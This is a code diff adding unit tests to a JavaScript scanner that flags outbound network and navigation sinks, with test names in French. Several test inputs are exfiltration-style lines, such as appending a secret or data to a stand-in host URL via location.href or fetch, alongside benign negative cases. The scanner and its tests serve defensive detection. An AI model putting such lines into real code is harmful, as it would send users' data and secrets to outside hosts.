@@ -31,6 +31,41 @@ describe('check-unsafe-sinks : code source', () => {
     expect(ids(code)).toEqual([]);
   });
 
+  it.each([
+    ['await fetch("https://x.test/?q=" + data);', 'net-fetch'],
+    ['window.fetch(url);', 'net-fetch'],
+    ['const x = new XMLHttpRequest();', 'net-xhr'],
+    ['new WebSocket("wss://x.test");', 'net-websocket'],
+    ['navigator.sendBeacon(url, data);', 'net-beacon'],
+    ['new EventSource("/stream");', 'net-eventsource'],
+    ['new RTCPeerConnection(cfg);', 'net-webrtc'],
+    ['new Worker("https://x.test/w.js");', 'net-worker'],
+    ['importScripts("https://x.test/a.js");', 'net-worker'],
+    ['location.href = "https://x.test/?d=" + secret;', 'nav-location'],
+    ['window.location.assign(url);', 'nav-location'],
+    ['location.replace(url);', 'nav-location'],
+    ['window.location = url;', 'nav-location'],
+    ['window.open(url);', 'nav-window-open'],
+  ])('détecte le canal sortant %s', (code, expected) => {
+    expect(ids(code)).toContain(expected);
+  });
+
+  it.each([
+    'window.location.hash = routeHref(id);',
+    'if (location.href === expected) return;',
+    'const prefetchHint = prefetch(x);',
+    'history.replaceState(null, "", canonical);',
+  ])('autorise la navigation interne et le code sûr : %s', (code) => {
+    expect(ids(code)).toEqual([]);
+  });
+
+  it('borne l\'extrait sur une ligne minifiée et centre la correspondance', () => {
+    const line = `${'a'.repeat(5000)};fetch(u);${'b'.repeat(5000)}`;
+    const [finding] = scanText(line, 'source');
+    expect(finding?.excerpt.length).toBeLessThanOrEqual(122);
+    expect(finding?.excerpt).toContain('fetch(u)');
+  });
+
   it('rapporte le numéro de ligne exact', () => {
     const findings = scanText('const a = 1;\nconst b = 2;\nel.innerHTML = a;', 'source');
     expect(findings).toHaveLength(1);
